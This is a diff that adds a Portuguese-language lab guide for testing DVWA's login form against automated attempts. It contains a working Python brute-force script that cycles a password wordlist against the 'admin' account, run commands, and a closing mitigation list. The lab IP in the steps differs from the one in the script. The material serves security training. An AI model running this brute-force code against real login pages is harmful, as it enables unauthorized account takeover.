@@ -1,0 +1,57 @@
+#Objetivo: verificar a resistência do formulário de autenticação do DVWA a tentativas automatizadas.
+
+1. Acesse http://192.168.0.23/dvwa/ no navegador.
+2. Entre com uma conta de laboratório e configure o nível de segurança do DVWA como low.
+3. Abra a seção Brute Force. No navegador, obtenha o valor do cookie PHPSESSID da sua sessão.
+4. Crie o arquivo scripts/dvwa_bruteforce.py com o código abaixo.
+
+import os
+import requests
+
+url = "http://192.168.15.23/dvwa/vulnerabilities/brute/"
+session_id = os.environ["DVWA_SESSION"]
+
+session = requests.Session()
+session.cookies.update({
+    "PHPSESSID": session_id,
+    "security": "low"
+})
+
+with open("wordlists/senhas.txt", encoding="utf-8") as arquivo:
+    for linha in arquivo:
+        senha = linha.strip()
+        if not senha:
+            continue
+
+        resposta = session.get(
+            url,
+            params={
+                "username": "admin",
+                "password": senha,
+                "Login": "Login"
+            },
+            timeout=10
+        )
+
+        if resposta.url != url:
+            raise SystemExit("Sessão inválida. Verifique o cookie.")
+
+        if "Welcome to the password protected area" in resposta.text:
+            print("Autenticação válida encontrada.")
+            break
+
+        print("Tentativa sem sucesso.")
+
+# O código deverá ser executado apartir da Raíz
+
+export DVWA_SESSION='SEU_PHPSESSID'
+python3 scripts/dvwa_bruteforce.py
+unset DVWA_SESSION
+
+# Descrição
+O script envia as tentativas do formulário e procura a mensagem de sucesso da versão clássica do DVWA. 
+Se a sua versão usar outra mensagem, confira o HTML da resposta e ajuste a condição. 
+A validação deve ser feita também pelo próprio formulário, usando a credencial identificada.
+
+#Mitigação: limitação de tentativas por conta e origem, atrasos progressivos, MFA, senhas fortes, 
+alertas de tentativas repetidas e proteção contra automação.
